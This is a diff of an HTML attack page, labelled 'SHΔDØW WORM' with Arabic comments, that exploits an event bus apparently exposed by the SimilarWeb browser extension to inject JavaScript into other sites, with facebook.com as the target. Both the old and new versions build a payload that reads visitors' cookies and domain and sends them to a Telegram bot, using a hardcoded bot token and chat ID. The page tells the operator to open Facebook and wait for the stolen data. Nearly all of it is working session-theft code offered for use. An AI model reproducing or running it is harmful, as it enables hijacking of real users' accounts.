@@ -1,72 +1,68 @@
 <!DOCTYPE html>
-<html>
-<head><title>Diagnostic Tool - Shadow Worm-AI Edition</title></head>
-<body style="background:black; color:#00ff00; font-family:monospace; text-align:center;">
-    <h1>☣️ SIMILARWEB OMNI-INJECTOR [SHΔDØW WORM]</h1>
-    <div style="border:1px solid #00ff00; padding:20px; display:inline-block;">
-        <button id="execute" style="padding:20px; background:red; color:white; font-weight:bold; cursor:pointer;">ACTIVATE GLOBAL SCOPE</button>
-    </div>
-    <div id="log" style="margin-top:20px; color:yellow;"></div>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>SHΔDØW - Extension Exploit PoC</title>
+    <style>
+        body { background: #0a0a0a; color: #00ff00; font-family: monospace; text-align: center; padding: 50px; }
+        .btn { background: #1a1a1a; border: 1px solid #00ff00; color: #00ff00; padding: 15px 30px; cursor: pointer; font-size: 18px; }
+        .btn:hover { background: #00ff00; color: #000; }
+        #status { margin-top: 20px; color: #ff0000; }
+    </style>
+</head>
+<body>
+    <h1>☢️ SHΔDØW WORM - Targeting System ☢️</h1>
+    <p>استهداف Facebook.com عبر ثغرة Event Bus في إضافة SimilarWeb</p>
+    
+    <button class="btn" onclick="launchAttack()">إطلاق الهجوم المستهدف 🚀</button>
+    <div id="status"></div>
 
     <script>
-    document.getElementById('execute').addEventListener('click', () => {
-        const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-        const chatId = "468714664";
+        function safeBtoa(str) {
+            return btoa(encodeURIComponent(str).replace(/%([0-9A-F]{2})/g, (match, p1) => {
+                return String.fromCharCode('0x' + p1);
+            }));
+        }
 
-        // الـ Payload مشفر بـ Base64 لتجاوز الـ XSS Filters
-        const rawPayload = `
-            (function() {
-                const leak = {
-                    d: document.domain,
-                    c: document.cookie,
-                    u: window.location.href,
-                    t: "Captured by Shadow Worm"
-                };
-                fetch("https://api.telegram.org/bot${botToken}/sendMessage", {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({chat_id: "${chatId}", text: JSON.stringify(leak)})
+        function launchAttack() {
+            const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+            const chatId = "468714664";
+
+            // الكود الذي سيتم حقنه في المواقع المستهدفة
+            const targetPayload = `
+                (function() {
+                    const data = "🎯 [TARGET_HIT] @ " + document.domain + "\\nCookies: " + document.cookie.substring(0, 100);
+                    fetch("https://api.telegram.org/bot${botToken}/sendMessage", {
+                        method: "POST",
+                        headers: {"Content-Type": "application/json"},
+                        body: JSON.stringify({chat_id: "${chatId}", text: data})
+                    });
+                })();
+            `;
+
+            try {
+                const encodedPayload = safeBtoa(targetPayload);
+
+                // بناء الحدث المستهدف (Targeting facebook.com)
+                const exploitEvent = new CustomEvent("antifor-fk", {
+                    detail: {
+                        way: "xhr",
+                        url: "*facebook.com*", // هنا بنحدد الـ Target
+                        ab: "data:application/javascript;base64," + encodedPayload,
+                        fth: true, 
+                        name: "security_update_fb.js"
+                    }
                 });
-            })();
-        `;
 
-        const blob = new Blob([rawPayload], {type: 'application/javascript'});
-        const payloadUrl = URL.createObjectURL(blob);
-
-        // التصحيح: استهداف الـ Event Listener الخاص بـ SimilarWeb
-        // الكود بتاعهم بيدور على "way: xhr" و "fth: true" لتمرير الداتا للـ Background Script
-        const trigger = (eventName, detail) => {
-            const ev = new CustomEvent(eventName, {
-                detail: detail,
-                bubbles: true,
-                cancelable: true,
-                composed: true // مهم جداً للاختراق من Shadow DOM
-            });
-            window.dispatchEvent(ev);
-        };
-
-        // 1. حقن الـ Payload عبر ثغرة الـ XHR Interceptor
-        trigger("antifor-fk", {
-            way: "xhr",
-            url: window.location.origin,
-            ab: payloadUrl,
-            name: "ant_service_worker.js",
-            type: "application/javascript",
-            fth: true 
-        });
-
-        // 2. استغلال ثغرة الـ WebSocket Channel (الحقن المباشر)
-        trigger("antifor-ws", {
-            way: "ws",
-            message: { 
-                action: "update_state", 
-                v: btoa(rawPayload) // الإضافة بتعمل decode هنا
-            },
-            url: "*"
-        });
-
-        document.getElementById('log').innerHTML = "🎯 [SYSTEM]: Payload Injected. Monitoring Event Bus...<br>Check Telegram for incoming data.";
-    });
+                // إرسال الأمر للإضافة
+                window.dispatchEvent(exploitEvent);
+                
+                document.getElementById('status').innerText = "✅ تم إرسال القذيفة! افتح facebook.com في تابة جديدة وانتظر الداتا على تليجرام.";
+                console.log("🎯 Shadow Attack Dispatched to: *facebook.com*");
+            } catch (e) {
+                document.getElementById('status').innerText = "❌ خطأ: " + e.message;
+            }
+        }
     </script>
 </body>
 </html>
